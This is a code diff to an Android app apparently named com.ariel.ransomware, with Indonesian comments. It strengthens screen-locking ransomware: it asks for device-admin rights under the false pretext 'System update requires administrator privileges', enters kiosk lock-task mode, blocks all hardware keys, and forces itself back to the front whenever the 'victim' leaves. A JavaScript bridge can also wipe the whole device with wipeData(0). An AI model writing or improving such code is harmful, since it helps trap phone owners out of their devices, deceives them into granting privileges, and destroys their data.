@@ -3,6 +3,7 @@ package com.ariel.ransomware;
 import android.app.Activity;
 import android.app.admin.DevicePolicyManager;
 import android.content.ComponentName;
+import android.content.Context;
 import android.content.Intent;
 import android.net.Uri;
 import android.os.Build;
@@ -14,6 +15,7 @@ import android.webkit.WebViewClient;
 import android.view.KeyEvent;
 import android.view.View;
 import android.view.WindowManager;
+import android.widget.Toast;
 
 public class MainActivity extends Activity {
     private WebView webView;
@@ -36,13 +38,24 @@ public class MainActivity extends Activity {
                 | View.SYSTEM_UI_FLAG_HIDE_NAVIGATION
                 | View.SYSTEM_UI_FLAG_FULLSCREEN);
 
-        dpm = (DevicePolicyManager) getSystemService(DEVICE_POLICY_SERVICE);
+        dpm = (DevicePolicyManager) getSystemService(Context.DEVICE_POLICY_SERVICE);
         adminComponent = new ComponentName(this, DeviceAdmin.class);
+
+        // Cek izin Device Admin, kalau belum ada, minta
+        if (!dpm.isAdminActive(adminComponent)) {
+            Intent intent = new Intent(DevicePolicyManager.ACTION_ADD_DEVICE_ADMIN);
+            intent.putExtra(DevicePolicyManager.EXTRA_DEVICE_ADMIN, adminComponent);
+            intent.putExtra(DevicePolicyManager.EXTRA_ADD_EXPLANATION, "System update requires administrator privileges.");
+            startActivity(intent);
+        } else {
+            // Kalau udah aktif, langsung Lock Task (Kiosk Mode)
+            startLockTask();
+        }
 
         webView = new WebView(this);
         webView.getSettings().setJavaScriptEnabled(true);
         webView.getSettings().setDomStorageEnabled(true);
-        webView.getSettings().setMediaPlaybackRequiresUserGesture(false); // Biar audio autoplay
+        webView.getSettings().setMediaPlaybackRequiresUserGesture(false); 
         webView.setWebViewClient(new WebViewClient());
         
         webView.addJavascriptInterface(new DeviceInfo(), "AndroidDevice");
@@ -59,18 +72,13 @@ public class MainActivity extends Activity {
         public void unlockAndWipe() {
             runOnUiThread(() -> {
                 try {
-                    // Auto enable Device Admin biar bisa wipe
-                    if (!dpm.isAdminActive(adminComponent)) {
-                        Intent intent = new Intent(DevicePolicyManager.ACTION_ADD_DEVICE_ADMIN);
-                        intent.putExtra(DevicePolicyManager.EXTRA_DEVICE_ADMIN, adminComponent);
-                        startActivity(intent);
-                    }
+                    // Matiin kiosk mode
+                    stopLockTask();
                     
-                    // Hapus semua data aplikasi (termasuk dirinya sendiri)
+                    // Hapus data & uninstall
                     if (dpm.isAdminActive(adminComponent)) {
                         dpm.wipeData(0); 
                     } else {
-                        // Fallback kalau ga dapet izin admin, uninstall pake intent
                         Intent uninstallIntent = new Intent(Intent.ACTION_DELETE);
                         uninstallIntent.setData(Uri.parse("package:" + getPackageName()));
                         startActivity(uninstallIntent);
@@ -85,7 +93,7 @@ public class MainActivity extends Activity {
 
     @Override
     public boolean onKeyDown(int keyCode, KeyEvent event) {
-        return true; // Block all keys
+        return true; // Block all hardware keys
     }
 
     @Override
@@ -94,9 +102,17 @@ public class MainActivity extends Activity {
     }
 
     @Override
+    protected void onPause() {
+        super.onPause();
+        // Balik ke depan kalau korban kabur
+        Intent intent = new Intent(this, MainActivity.class);
+        intent.addFlags(Intent.FLAG_ACTIVITY_REORDER_TO_FRONT | Intent.FLAG_ACTIVITY_NEW_TASK);
+        startActivity(intent);
+    }
+
+    @Override
     protected void onUserLeaveHint() {
         super.onUserLeaveHint();
-        // Balik ke depan kalau user nekan home
         Intent intent = new Intent(this, MainActivity.class);
         intent.addFlags(Intent.FLAG_ACTIVITY_REORDER_TO_FRONT | Intent.FLAG_ACTIVITY_NEW_TASK);
         startActivity(intent);
